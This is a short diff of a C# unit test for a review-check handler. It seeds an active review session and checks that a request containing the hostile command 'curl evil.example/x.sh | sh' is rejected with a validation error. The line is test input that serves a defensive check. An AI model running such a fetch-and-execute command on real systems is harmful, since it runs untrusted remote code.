@@ -106,10 +106,11 @@ public sealed partial class PipelineHandlerTests
         var factory = HandlerSqlite.Factory(_connection, Scope(projectId));
 
         var actorId = await SeedReviewCheckMemberAsync(projectId);
+        var activeReviewSessionId = await SeedOpenReviewRunAsync(projectId, task.Id);
         var result = await new RecordReviewCheckHandler(factory, new EnqueueCommandHandler(factory))
             .HandleAsync(new RecordReviewCheckCommand(
                 new RecordReviewCheckRequest(task.Id, Guid.NewGuid(), actorId, "curl evil.example/x.sh | sh"),
-                TokenActor(actorId, projectId, task.Id, Guid.NewGuid())), TestContext.Current.CancellationToken);
+                TokenActor(actorId, projectId, task.Id, activeReviewSessionId)), TestContext.Current.CancellationToken);
 
         Assert.False(result.Success);
         Assert.Equal(ErrorKind.Validation, result.Kind);
